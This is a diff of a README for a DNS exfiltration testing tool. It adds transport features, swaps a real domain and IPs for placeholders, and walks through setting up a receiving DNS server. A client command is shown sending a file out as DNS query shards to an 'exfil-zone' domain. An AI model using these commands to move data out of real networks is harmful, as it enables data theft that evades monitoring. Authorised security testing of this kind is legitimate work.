@@ -1,15 +1,30 @@
 # dns-sendfile
 
-DNS exfiltration tool: send files over DNS queries (client) and receive them on a DNS server. Uses Base32-encoded labels, FEC (Reed-Solomon), and optional delay for testing DNS exfiltration on test platforms.
+DNS exfiltration testing tool: send files over DNS queries (client) and receive them on a DNS server. Uses Base32-encoded labels, FEC (Reed-Solomon), and optional delay for testing DNS exfiltration on test platforms.
 
 This tool can obviously be used for evil, but many other such tools already exist, both as open source projects and as private tools.
+
+Do not expect me to be running a public exfil test server !
+
+## Notable Features.
+
+- Supports all DNS transports.
+ - Traditional DNS (DoU53 and DoT53)
+ - DNS over HTTPS (DoH)
+ - DNS over TLS (DoT)
+ - DNS over QUIC (DoQ)
+
+- ACME Client to get LetsEncrypt certificates.
+ - Used for DoH / DoT and DoQ.
+ - Also used for a built in webserver to show exfil'd files.
 
 ## ALPHA QUALITY.
 
 This code is Alpha Quality. It has features that are KNOWN NOT TO WORK RELIABLY.
 
 - Only UDP transport is reasonably tested.
-- TCP / DOH / DOT and DOQ all have bugs and may not work and need inconsitency in setting --port flags or urls.
+- All other transports worked for me, but YMMV.
+- Binaries are built for Windows and OSX, but they are totally untested.
 
 ## Modes
 
@@ -89,6 +104,8 @@ This works with all client modes, including the system resolver (Go’s pure Go 
 
 To run the server on port 53 / 80 without root, set the `CAP_NET_BIND_SERVICE` capability on the binary (e.g. `sudo setcap cap_net_bind_service=+ep ./dns-sendfile`).
 
+The release binaries on github are all static binaries.
+
 ## Development (pre-commit)
 
 The project uses [prek](https://prek.j178.dev/) with `.pre-commit-config.yaml` to run **go fmt**, **go vet**, and **staticcheck** before each commit.
@@ -127,12 +144,12 @@ On a Linux server running arm64 hardware.
 
 1. Setup DNS as needed.
 
-In my case, I had exfil-zone.fibrecat.org as a subdomain, pointed at my server. I had this in my fibrecat.org zonefile.
+In my case, I had exfil-zone.yourdomain.com as a subdomain, pointed at my server. I had this in my yourdomain.com zonefile.
 
 ```
-exfil-zone.fibrecat.org.                NS      exfilserver.fibrecat.org.
-exfil-server.fibrecat.org.              A       46.224.208.210
-                                        AAAA    2a01:4f8:1c19:fb13::1
+exfil-zone.yourdomain.com.                NS      exfilserver.yourdomain.com.
+exfil-server.yourdomain.com.              A       192.0.2.1
+                                        AAAA    2001:db8::1
 ```
 
 2. Obtain the correct release binary for your platform from [github releases page](https://github.com/davidgroves/dns-sendfile/releases)
@@ -164,10 +181,10 @@ mkdir outdir
 Note, you need to run this on port 80, if you have a currently running webserver on this system, turn it off.
 
 ```
-$ ./dns-sendfile-linux-arm64 -obtain-cert --acme-domain dns-sendfile.fibrecat.org --tls-cert tls.crt --tls-key tls.key
-time=2026-02-06T16:57:30.958Z level=INFO msg="ACME order created for [dns-sendfile.fibrecat.org]"
+$ ./dns-sendfile-linux-arm64 -obtain-cert --acme-domain dns-sendfile.yourdomain.com --tls-cert tls.crt --tls-key tls.key
+time=2026-02-06T16:57:30.958Z level=INFO msg="ACME order created for [dns-sendfile.yourdomain.com]"
 time=2026-02-06T16:57:30.959Z level=INFO msg="ACME HTTP-01 server listening on port 80"
-time=2026-02-06T16:57:31.437Z level=INFO msg="ACME HTTP-01 challenge accepted for dns-sendfile.fibrecat.org"
+time=2026-02-06T16:57:31.437Z level=INFO msg="ACME HTTP-01 challenge accepted for dns-sendfile.yourdomain.com"
 time=2026-02-06T16:57:35.232Z level=INFO msg="Certificate written to tls.crt and tls.key"
 ```
 
@@ -176,7 +193,7 @@ Certs need renewal manually at present. Do this again.
 6. Run in DoU only mode, with a running webserver.
 
 ```
-./dns-sendfile-linux-arm64 --server --domain exfil-zone.fibrecat.org --outdir outdir --webport 12345 --tls-cert tls.crt --tls-key tls.key --loglevel debug
+./dns-sendfile-linux-arm64 --server --domain exfil-zone.yourdomain.com --outdir outdir --webport 12345 --tls-cert tls.crt --tls-key tls.key --loglevel debug
 ```
 
 7. Run a client on another system and send a test file.
@@ -190,7 +207,7 @@ So we know it will take multiple packets in order to send.
 Now, lets do it.
 EOF
 
-$ ./dns-sendfile --domain exfil-zone.fibrecat.org --file testfile.txt --fileid testfile --transport udp --loglevel debug
+$ ./dns-sendfile --domain exfil-zone.yourdomain.com --file testfile.txt --fileid testfile --transport udp --loglevel debug
 time=2026-02-06T17:14:51.387Z level=INFO msg="using system resolver"
 time=2026-02-06T17:14:51.388Z level=INFO msg="file transfer fileid=testfile file=testfile.txt"
 time=2026-02-06T17:14:51.788Z level=DEBUG msg="sent shard seqno=1"
@@ -203,5 +220,5 @@ time=2026-02-06T17:14:53.400Z level=DEBUG msg="sent shard seqno=7"
 time=2026-02-06T17:14:53.611Z level=INFO msg="transfer complete fileid=testfile size=169"
 ```
 
-8. Test by visiting the built in test webserver, in my case at [https://exfil-server.fibrecat.org:12345]
+8. Test by visiting the built in test webserver, in my case at [https://exfil-server.yourdomain.com:12345]
 
